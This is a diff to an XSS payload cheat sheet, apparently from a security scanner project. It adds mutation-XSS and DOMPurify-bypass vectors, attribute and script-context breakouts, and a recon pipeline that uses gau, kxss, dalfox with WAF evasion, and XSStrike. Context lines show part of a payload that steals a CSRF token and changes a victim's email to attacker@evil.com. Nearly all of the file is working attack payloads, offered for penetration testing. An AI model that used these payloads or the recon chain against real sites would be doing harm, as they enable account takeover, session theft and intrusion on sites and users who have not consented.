@@ -1,5 +1,11 @@
 # XSS Payloads — basic to WAF-bypass
-# Source: XSSRush + XSS-Rat 2026 guide + manual additions
+# Curated from public, maintained sources (verify the canonical sheet for the newest vectors):
+#   - PortSwigger XSS cheat sheet (canonical, updated 2025): https://portswigger.net/web-security/cross-site-scripting/cheat-sheet
+#   - PayloadsAllTheThings / XSS: https://swisskyrepo.github.io/PayloadsAllTheThings/XSS%20Injection
+#   - Proviesec/xss-payload-list (polyglots): https://github.com/Proviesec/xss-payload-list
+#   - terjanq/Tiny-XSS-Payloads (short vectors): https://github.com/terjanq/Tiny-XSS-Payloads
+#   - HackTricks XSS. Original author seed: XSSRush / XSS-Rat guide + manual additions.
+# Tooling (see the "Recon + tools" block at the bottom of this file).
 
 # ── Basic ────────────────────────────────────────────────────────────────────
 <script>alert(1)</script>
@@ -63,3 +69,39 @@ fetch('/settings').then(r=>r.text()).then(h=>{
   body:'email=attacker@evil.com&csrf_token='+t[1]});
 });
 </script>
+
+# ── Modern / mutation & markup-injection vectors (PortSwigger-class) ──────────
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<template><s><template></s><img src=x onerror=alert(1)></template>
+<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;/mglyph&gt;&lt;img&Tab;src=x&Tab;onerror=alert(1)&gt;">
+<xmp><a title="</xmp><img src=x onerror=alert(1)>"></a>
+<style>@keyframes x{}</style><xss style="animation-name:x" onanimationend="alert(1)"></xss>
+<form><button formaction=javascript:alert(1)>x</button>
+<details open ontoggle=alert(1)>
+<marquee onstart=alert(1)>
+# script-gadget / sanitizer-bypass (DOMPurify era): test mutation XSS in the real DOM
+<svg></p><style><a id="</style><img src=x onerror=alert(1)>">
+
+# ── Attribute / JS-context breakouts (pick by reflection context) ────────────
+"><svg onload=alert(1)>
+'><svg onload=alert(1)>
+</script><svg onload=alert(1)>
+";alert(1);//
+`-alert(1)-`
+</title><svg/onload=alert(1)>
+
+# ══════════════════════════════════════════════════════════════════════════════
+# RECON + TOOLS — how the pros find reflected/DOM/blind XSS (public, maintained)
+# ══════════════════════════════════════════════════════════════════════════════
+# 1) Harvest URLs, keep the ones with params:
+#    gau target.com | gf xss | qsreplace '"><svg onload=confirm(1)>' | anew cand.txt
+# 2) Reflection first (cheap), then confirm (headless):
+#    cat cand.txt | kxss                 # Emoe/kxss — which chars reflect unencoded
+#    cat cand.txt | Gxss -c 50           # KathanP19/Gxss — reflection at scale
+#    cat cand.txt | dalfox pipe --skip-bav --waf-evasion   # hahwul/dalfox — verify w/ headless
+# 3) Smarter payload selection / DOM:
+#    python3 XSStrike.py -u "<URL>"      # s0md3v/XSStrike — context-aware fuzzing
+#    Burp DOM Invader                    # best for DOM-sink tracing (source→sink)
+# 4) Blind/stored: use an XSS-Hunter-style collector; swap YOUR_XSSHUNTER above for your host.
+# This scanner's --xss module is the reflection stage; pipe its mined params into dalfox
+# (--import-dalfox parses the results back in). OOB/headless confirmation = the proof.
